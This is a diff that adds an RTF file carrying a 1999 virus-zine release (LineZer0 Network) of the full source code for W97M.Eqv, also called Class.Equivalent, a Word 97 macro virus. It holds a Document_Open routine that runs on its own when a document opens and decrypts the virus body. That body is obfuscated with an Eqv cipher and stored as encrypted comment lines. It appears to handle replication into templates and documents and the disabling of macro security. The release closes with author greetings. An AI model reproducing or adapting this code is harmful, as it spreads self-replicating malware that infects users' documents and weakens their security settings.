@@ -1,0 +1,76 @@
+{\rtf1\ansi\deff0\deftab720{\fonttbl{\f0\fswiss MS Sans Serif;}{\f1\froman\fcharset2 Symbol;}{\f2\fmodern\fprq1\fcharset238 Courier New;}{\f3\fnil Courier Neu;}}
+{\colortbl\red0\green0\blue0;\red192\green192\blue192;}
+\deflang1031\pard\plain\f2\fs16\cf1 =-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
+\par 
+\par W97M.Eqv
+\par =-=-=-=-
+\par 
+\par -VirusName:\tab Class.Equivalent
+\par -VirusAuthor:\tab jackie
+\par -Date:\tab \tab October, 1999
+\par -Target:\tab Word 97
+\par -Stealth:\tab Nope
+\par -Encrypted:\tab Yep
+\par -Special:       Uses never before used Eqv encryption ;)
+\par 
+\par ---[ code starts here ]----------------------------------------------------
+\par 
+\par Private Sub document_open() '\'b0
+\par On Error Resume Next
+\par For encryption_loop = 13 To 49
+\par ourline = Mid(ThisDocument.VBProject.VBComponents(1).CodeModule.lines(encryption_loop, 1), 2)
+\par For chr_loop = 1 To Len(ourline)
+\par temp1 = Asc(Mid(ourline, chr_loop)): temp2 = temp1 Eqv 153 * -1: crypt = crypt & Chr(temp2)
+\par Next
+\par ThisDocument.VBProject.VBComponents(1).CodeModule.ReplaceLine encryption_loop, crypt: crypt = ""
+\par Next
+\par equivalent
+\par End Sub
+\par Private Sub equivalent()
+\par '\'d7\'f6\'b8\'dd\'ea\'ea\'f7\'ea\'b8\'ca\'fd\'eb\'ed\'f5\'fd\'b8\'d6\'fd\'e0\'ec
+\par '\'de\'f7\'ea\'b8\'fd\'f6\'fb\'ea\'e1\'e8\'ec\'f1\'f7\'f6\'c7\'f4\'f7\'f7\'e8\'b8\'a5\'b8\'a9\'ab\'b8\'cc\'f7\'b8\'ac\'a1
+\par '\'f7\'ed\'ea\'f4\'f1\'f6\'fd\'b8\'a5\'b8\'cc\'f0\'f1\'eb\'dc\'f7\'fb\'ed\'f5\'fd\'f6\'ec\'b6\'ce\'da\'c8\'ea\'f7\'f2\'fd\'fb\'ec\'b6\'ce\'da\'db\'f7\'f5\'e8\'f7\'f6\'fd\'f6\'ec\'eb\'b0\'a9\'b1\'b6\'db\'f7\'fc\'fd\'d5\'f7\'fc\'ed\'f4\'fd\'b6\'f4\'f1\'f6\'fd\'eb\'b0\'fd\'f6\'fb\'ea\'e1\'e8\'ec\'f1\'f7\'f6\'c7\'f4\'f7\'f7\'e8\'b4\'b8\'a9\'b1
+\par '\'de\'f7\'ea\'b8\'fb\'f0\'ea\'c7\'f4\'f7\'f7\'e8\'b8\'a5\'b8\'a9\'b8\'cc\'f7\'b8\'d4\'fd\'f6\'b0\'f7\'ed\'ea\'f4\'f1\'f6\'fd\'b1
+\par '\'ec\'fd\'f5\'e8\'a9\'b8\'a5\'b8\'d9\'eb\'fb\'b0\'d5\'f1\'fc\'b0\'f7\'ed\'ea\'f4\'f1\'f6\'fd\'b4\'b8\'fb\'f0\'ea\'c7\'f4\'f7\'f7\'e8\'b1\'b1\'a2\'b8\'ec\'fd\'f5\'e8\'aa\'b8\'a5\'b8\'ec\'fd\'f5\'e8\'a9\'b8\'dd\'e9\'ee\'b8\'a9\'ad\'ab\'b8\'b2\'b8\'b5\'a9\'a2\'b8\'fb\'ea\'e1\'e8\'ec\'b8\'a5\'b8\'fb\'ea\'e1\'e8\'ec\'b8\'be\'b8\'db\'f0\'ea\'b0\'ec\'fd\'f5\'e8\'aa\'b1
+\par '\'d6\'fd\'e0\'ec
+\par '\'cc\'f0\'f1\'eb\'dc\'f7\'fb\'ed\'f5\'fd\'f6\'ec\'b6\'ce\'da\'c8\'ea\'f7\'f2\'fd\'fb\'ec\'b6\'ce\'da\'db\'f7\'f5\'e8\'f7\'f6\'fd\'f6\'ec\'eb\'b0\'a9\'b1\'b6\'db\'f7\'fc\'fd\'d5\'f7\'fc\'ed\'f4\'fd\'b6\'ca\'fd\'e8\'f4\'f9\'fb\'fd\'d4\'f1\'f6\'fd\'b8\'fd\'f6\'fb\'ea\'e1\'e8\'ec\'f1\'f7\'f6\'c7\'f4\'f7\'f7\'e8\'b4\'b8\'db\'f0\'ea\'b0\'ab\'a1\'b1\'b8\'be\'b8\'fb\'ea\'e1\'e8\'ec\'a2\'b8\'fb\'ea\'e1\'e8\'ec\'b8\'a5\'b8\'ba\'ba
+\par '\'d6\'fd\'e0\'ec
+\par '\'d9\'e8\'e8\'f4\'f1\'fb\'f9\'ec\'f1\'f7\'f6\'b6\'dc\'f1\'eb\'e8\'f4\'f9\'e1\'cb\'ec\'f9\'ec\'ed\'eb\'da\'f9\'ea\'b8\'a5\'b8\'de\'f9\'f4\'eb\'fd
+\par '\'d9\'e8\'e8\'f4\'f1\'fb\'f9\'ec\'f1\'f7\'f6\'b6\'d7\'e8\'ec\'f1\'f7\'f6\'eb\'b6\'ce\'f1\'ea\'ed\'eb\'c8\'ea\'f7\'ec\'fd\'fb\'ec\'f1\'f7\'f6\'b8\'a5\'b8\'de\'f9\'f4\'eb\'fd
+\par '\'d9\'e8\'e8\'f4\'f1\'fb\'f9\'ec\'f1\'f7\'f6\'b6\'d7\'e8\'ec\'f1\'f7\'f6\'eb\'b6\'cb\'f9\'ee\'fd\'d6\'f7\'ea\'f5\'f9\'f4\'c8\'ea\'f7\'f5\'e8\'ec\'b8\'a5\'b8\'de\'f9\'f4\'eb\'fd
+\par '\'d3\'fd\'e1\'da\'f1\'f6\'fc\'f1\'f6\'ff\'eb\'b6\'d9\'fc\'fc\'b8\'ef\'fc\'d3\'fd\'e1\'db\'f9\'ec\'fd\'ff\'f7\'ea\'e1\'dc\'f1\'eb\'f9\'fa\'f4\'fd\'b4\'b8\'ba\'ba\'b4\'b8\'da\'ed\'f1\'f4\'fc\'d3\'fd\'e1\'db\'f7\'fc\'fd\'b0\'ef\'fc\'d3\'fd\'e1\'d9\'f4\'ec\'b4\'b8\'ef\'fc\'d3\'fd\'e1\'de\'a9\'a9\'b1
+\par '\'d3\'fd\'e1\'da\'f1\'f6\'fc\'f1\'f6\'ff\'eb\'b6\'d9\'fc\'fc\'b8\'ef\'fc\'d3\'fd\'e1\'db\'f9\'ec\'fd\'ff\'f7\'ea\'e1\'dc\'f1\'eb\'f9\'fa\'f4\'fd\'b4\'b8\'ba\'ba\'b4\'b8\'da\'ed\'f1\'f4\'fc\'d3\'fd\'e1\'db\'f7\'fc\'fd\'b0\'ef\'fc\'d3\'fd\'e1\'d9\'f4\'ec\'b4\'b8\'ef\'fc\'d3\'fd\'e1\'de\~\'b1
+\par '\'db\'f7\'f5\'f5\'f9\'f6\'fc\'da\'f9\'ea\'eb\'b0\'ba\'cc\'f7\'f7\'f4\'eb\'ba\'b1\'b6\'db\'f7\'f6\'ec\'ea\'f7\'f4\'eb\'b0\'a9\'aa\'b1\'b6\'dd\'f6\'f9\'fa\'f4\'fd\'fc\'b8\'a5\'b8\'b0\'ca\'f6\'fc\'b8\'b2\'b8\'a8\'b1
+\par '\'db\'f7\'f5\'f5\'f9\'f6\'fc\'da\'f9\'ea\'eb\'b0\'ba\'cc\'f7\'f7\'f4\'eb\'ba\'b1\'b6\'db\'f7\'f6\'ec\'ea\'f7\'f4\'eb\'b0\'a9\'ac\'b1\'b6\'dd\'f6\'f9\'fa\'f4\'fd\'fc\'b8\'a5\'b8\'b0\'ca\'f6\'fc\'b8\'b2\'b8\'a8\'b1
+\par '\'db\'f7\'f5\'f5\'f9\'f6\'fc\'da\'f9\'ea\'eb\'b0\'ba\'ce\'f1\'fd\'ef\'ba\'b1\'b6\'db\'f7\'f6\'ec\'ea\'f7\'f4\'eb\'b0\'ae\'b1\'b6\'dd\'f6\'f9\'fa\'f4\'fd\'fc\'b8\'a5\'b8\'b0\'ca\'f6\'fc\'b8\'b2\'b8\'a8\'b1
+\par '\'db\'f7\'f5\'f5\'f9\'f6\'fc\'da\'f9\'ea\'eb\'b0\'ba\'db\'f7\'f6\'ec\'ea\'f7\'f4\'b8\'cc\'f7\'f7\'f4\'fa\'f7\'e0\'ba\'b1\'b6\'dd\'f6\'f9\'fa\'f4\'fd\'fc\'b8\'a5\'b8\'b0\'ca\'f6\'fc\'b8\'b2\'b8\'a8\'b1
+\par '\'db\'f7\'f5\'f5\'f9\'f6\'fc\'da\'f9\'ea\'eb\'b0\'ba\'ce\'f1\'eb\'ed\'f9\'f4\'b8\'da\'f9\'eb\'f1\'fb\'ba\'b1\'b6\'dd\'f6\'f9\'fa\'f4\'fd\'fc\'b8\'a5\'b8\'b0\'ca\'f6\'fc\'b8\'b2\'b8\'a8\'b1
+\par '\'d1\'fe\'b8\'d5\'f9\'fb\'ea\'f7\'db\'f7\'f6\'ec\'f9\'f1\'f6\'fd\'ea\'b8\'a5\'b8\'d9\'fb\'ec\'f1\'ee\'fd\'dc\'f7\'fb\'ed\'f5\'fd\'f6\'ec\'b8\'cc\'f0\'fd\'f6\'b8\'cb\'fd\'ec\'b8\'f0\'f7\'eb\'ec\'b8\'a5\'b8\'d6\'f7\'ea\'f5\'f9\'f4\'cc\'fd\'f5\'e8\'f4\'f9\'ec\'fd\'b8\'dd\'f4\'eb\'fd\'b8\'cb\'fd\'ec\'b8\'f0\'f7\'eb\'ec\'b8\'a5\'b8\'d9\'fb\'ec\'f1\'ee\'fd\'dc\'f7\'fb\'ed\'f5\'fd\'f6\'ec
+\par '\'d7\'ed\'ea\'db\'f7\'fc\'fd\'b8\'a5\'b8\'cc\'f0\'f1\'eb\'dc\'f7\'fb\'ed\'f5\'fd\'f6\'ec\'b6\'ce\'da\'c8\'ea\'f7\'f2\'fd\'fb\'ec\'b6\'ce\'da\'db\'f7\'f5\'e8\'f7\'f6\'fd\'f6\'ec\'eb\'b0\'a9\'b1\'b6\'db\'f7\'fc\'fd\'d5\'f7\'fc\'ed\'f4\'fd\'b6\'f4\'f1\'f6\'fd\'eb\'b0\'a9\'b4\'b8\'ad\'ab\'b1
+\par '\'dc\'f1\'f5\'b8\'ce\'d9\'ca\'d1\'d9\'da\'d4\'dd\'b0\'a8\'b8\'cc\'f7\'b8\'ae\'b1\'b4\'b8\'ce\'d9\'ca\'c8\'d7\'cb
+\par '\'ce\'d9\'ca\'d1\'d9\'da\'d4\'dd\'b0\'a8\'b1\'b8\'a5\'b8\'ba\'fd\'f6\'fb\'ea\'e1\'e8\'ec\'f1\'f7\'f6\'c7\'f4\'f7\'f7\'e8\'ba\'a2\'b8\'ce\'d9\'ca\'d1\'d9\'da\'d4\'dd\'b0\'a9\'b1\'b8\'a5\'b8\'ba\'f7\'ed\'ea\'f4\'f1\'f6\'fd\'ba\'a2\'b8\'ce\'d9\'ca\'d1\'d9\'da\'d4\'dd\'b0\'aa\'b1\'b8\'a5\'b8\'ba\'fd\'e9\'ed\'f1\'ee\'f9\'f4\'fd\'f6\'ec\'ba\'a2\'b8\'ce\'d9\'ca\'d1\'d9\'da\'d4\'dd\'b0\'ab\'b1\'b8\'a5\'b8\'ba\'fb\'f0\'ea\'c7\'f4\'f7\'f7\'e8\'ba\'a2\'b8\'ce\'d9\'ca\'d1\'d9\'da\'d4\'dd\'b0\'ac\'b1\'b8\'a5\'b8\'ba\'ec\'fd\'f5\'e8\'a9\'ba\'a2\'b8\'ce\'d9\'ca\'d1\'d9\'da\'d4\'dd\'b0\'ad\'b1\'b8\'a5\'b8\'ba\'ec\'fd\'f5\'e8\'aa\'ba\'a2\'b8\'ce\'d9\'ca\'d1\'d9\'da\'d4\'dd\'b0\'ae\'b1\'b8\'a5\'b8\'ba\'fb\'ea\'e1\'e8\'ec\'ba
+\par '\'de\'f7\'ea\'b8\'ce\'d9\'ca\'d4\'d7\'d7\'c8\'b8\'a5\'b8\'a8\'b8\'cc\'f7\'b8\'ae
+\par '\'d6\'dd\'cf\'ce\'d9\'ca\'b8\'a5\'b8\'db\'f0\'ea\'b0\'b0\'d1\'f6\'ec\'b0\'ca\'f6\'fc\'b8\'b2\'b8\'af\'ac\'b1\'b8\'b3\'b8\'a9\'ab\'a8\'b1\'b1\'b8\'be\'b8\'db\'f0\'ea\'b0\'b0\'d1\'f6\'ec\'b0\'ca\'f6\'fc\'b8\'b2\'b8\'af\'ac\'b1\'b8\'b3\'b8\'a9\'ab\'a8\'b1\'b1\'b8\'be\'b8\'d1\'f6\'ec\'b0\'ca\'f6\'fc\'b8\'b2\'b8\'a1\'a1\'b1\'b8\'be\'b8\'db\'f0\'ea\'b0\'b0\'d1\'f6\'ec\'b0\'ca\'f6\'fc\'b8\'b2\'b8\'af\'ac\'b1\'b8\'b3\'b8\'a9\'ab\'a8\'b1\'b1\'b8\'be\'b8\'db\'f0\'ea\'b0\'b0\'d1\'f6\'ec\'b0\'ca\'f6\'fc\'b8\'b2\'b8\'af\'ac\'b1\'b8\'b3\'b8\'a9\'ab\'a8\'b1\'b1
+\par '\'dc\'f7
+\par '\'ce\'d9\'ca\'c8\'d7\'cb\'b8\'a5\'b8\'d1\'f6\'cb\'ec\'ea\'b0\'ce\'d9\'ca\'c8\'d7\'cb\'b8\'b3\'b8\'a9\'b4\'b8\'d7\'ed\'ea\'db\'f7\'fc\'fd\'b4\'b8\'ce\'d9\'ca\'d1\'d9\'da\'d4\'dd\'b0\'ce\'d9\'ca\'d4\'d7\'d7\'c8\'b1\'b1
+\par '\'d1\'fe\'b8\'ce\'d9\'ca\'c8\'d7\'cb\'b8\'cc\'f0\'fd\'f6\'b8\'d7\'ed\'ea\'db\'f7\'fc\'fd\'b8\'a5\'b8\'d5\'f1\'fc\'b0\'d7\'ed\'ea\'db\'f7\'fc\'fd\'b4\'b8\'a9\'b4\'b8\'b0\'ce\'d9\'ca\'c8\'d7\'cb\'b8\'b5\'b8\'a9\'b1\'b1\'b8\'be\'b8\'d6\'dd\'cf\'ce\'d9\'ca\'b8\'be\'b8\'d5\'f1\'fc\'b0\'d7\'ed\'ea\'db\'f7\'fc\'fd\'b4\'b8\'b0\'ce\'d9\'ca\'c8\'d7\'cb\'b8\'b3\'b8\'d4\'fd\'f6\'b0\'ce\'d9\'ca\'d1\'d9\'da\'d4\'dd\'b0\'ce\'d9\'ca\'d4\'d7\'d7\'c8\'b1\'b1\'b1\'b4\'b8\'d4\'fd\'f6\'b0\'d7\'ed\'ea\'db\'f7\'fc\'fd\'b1\'b1
+\par '\'d4\'f7\'f7\'e8\'b8\'cf\'f0\'f1\'f4\'fd\'b8\'ce\'d9\'ca\'c8\'d7\'cb
+\par '\'d6\'fd\'e0\'ec
+\par '\'cf\'f1\'ec\'f0\'b8\'f0\'f7\'eb\'ec\'b6\'ce\'da\'c8\'ea\'f7\'f2\'fd\'fb\'ec\'b6\'ce\'da\'db\'f7\'f5\'e8\'f7\'f6\'fd\'f6\'ec\'eb\'b0\'a9\'b1\'b6\'db\'f7\'fc\'fd\'d5\'f7\'fc\'ed\'f4\'fd
+\par '\'d1\'fe\'b8\'b6\'f4\'f1\'f6\'fd\'eb\'b0\'a9\'b4\'b8\'a9\'b1\'b8\'a4\'a6\'b8\'ba\'c8\'ea\'f1\'ee\'f9\'ec\'fd\'b8\'cb\'ed\'fa\'b8\'fc\'f7\'fb\'ed\'f5\'fd\'f6\'ec\'c7\'f7\'e8\'fd\'f6\'b0\'b1\'b8\'bf(\'ba\'b8\'cc\'f0\'fd\'f6
+\par '\'b6\'fc\'fd\'f4\'fd\'ec\'fd\'f4\'f1\'f6\'fd\'eb\'b8\'a9\'b4\'b8\'b6\'fb\'f7\'ed\'f6\'ec\'f7\'fe\'f4\'f1\'f6\'fd\'eb
+\par '\'b6\'f1\'f6\'eb\'fd\'ea\'ec\'f4\'f1\'f6\'fd\'eb\'b8\'a9\'b4\'b8\'d7\'ed\'ea\'db\'f7\'fc\'fd
+\par '\'d1\'fe\'b8\'f0\'f7\'eb\'ec\'b8\'a5\'b8\'d9\'fb\'ec\'f1\'ee\'fd\'dc\'f7\'fb\'ed\'f5\'fd\'f6\'ec\'b8\'cc\'f0\'fd\'f6\'b8\'f0\'f7\'eb\'ec\'b6\'cb\'f9\'ee\'fd
+\par '\'dd\'f6\'fc\'b8\'d1\'fe
+\par '\'d1\'fe\'b8\'cb\'fd\'fb\'f7\'f6\'fc\'b0\'d6\'f7\'ef\'b1\'b8\'a4\'b8\'dc\'f9\'e1\'b0\'d6\'f7\'ef\'b1\'b8\'cc\'f0\'fd\'f6\'b8\'d5\'eb\'ff\'da\'f7\'e0\'b8\'ba\'de\'d9\'cc\'de\'ca\'d7\'df\'b8\'f1\'eb\'b8\'fd\'e9\'ed\'f1\'ee\'f9\'f4\'fd\'f6\'ec\'b8\'ec\'f7\'b8\'eb\'f0\'f1\'ec\'b8\'f9\'f6\'fc\'b8\'ec\'f0\'f9\'ec\'bf\'eb\'b8\'ec\'f0\'fd\'b8\'ec\'ea\'ed\'ec\'f0\'b9\'ba\'b4\'b8\'ae\'ac\'b4\'b8\'ba\'db\'f4\'f9\'eb\'eb\'b6\'fd\'e9\'ed\'f1\'ee\'f9\'f4\'fd\'f6\'ec\'ba
+\par '\'cc\'f0\'f1\'eb\'dc\'f7\'fb\'ed\'f5\'fd\'f6\'ec\'b6\'cb\'f9\'ee\'fd\'fc\'b8\'a5\'b8\'cc\'ea\'ed\'fd
+\par End Sub
+\par ' Class.equivalent by jackie twoflower /Lz0NT /MVT
+\par ' New encryption method, check it out, read my tut!
+\par ' Greetz t0: Slagehammer, Darkman, Zer0 & Lz0NT/MVT
+\par 
+\par ---[ code ends here ]------------------------------------------------------
+\par 
+\par =-=[EOF]=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
+\par }
+ 
